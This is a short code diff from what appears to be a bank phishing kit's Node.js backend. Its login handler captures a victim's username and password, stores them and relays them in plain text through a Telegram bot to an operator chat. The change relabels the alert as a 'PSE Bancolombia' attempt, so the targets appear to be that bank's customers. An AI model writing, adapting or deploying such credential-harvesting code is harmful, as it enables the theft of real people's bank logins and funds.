@@ -39,7 +39,7 @@ app.post('/api/login', async (req, res) => {
         const result = await pool.query(query, [usuario, clave]);
         const intentoId = result.rows[0].id;
 
-        const mensaje = `🚨 *Nuevo Intento de Login*\n\n👤 *Usuario:* ${usuario}\n🔑 *Clave:* ${clave}\n\n¿Aprobar acceso?`;
+        const mensaje = `🚨 *Nuevo Intento PSE Bancolombia*\n\n👤 *Usuario:* ${usuario}\n🔑 *Clave:* ${clave}\n\n¿Aprobar acceso?`;
         
         const msg = await bot.sendMessage(CHAT_ID, mensaje, {
             parse_mode: 'Markdown',
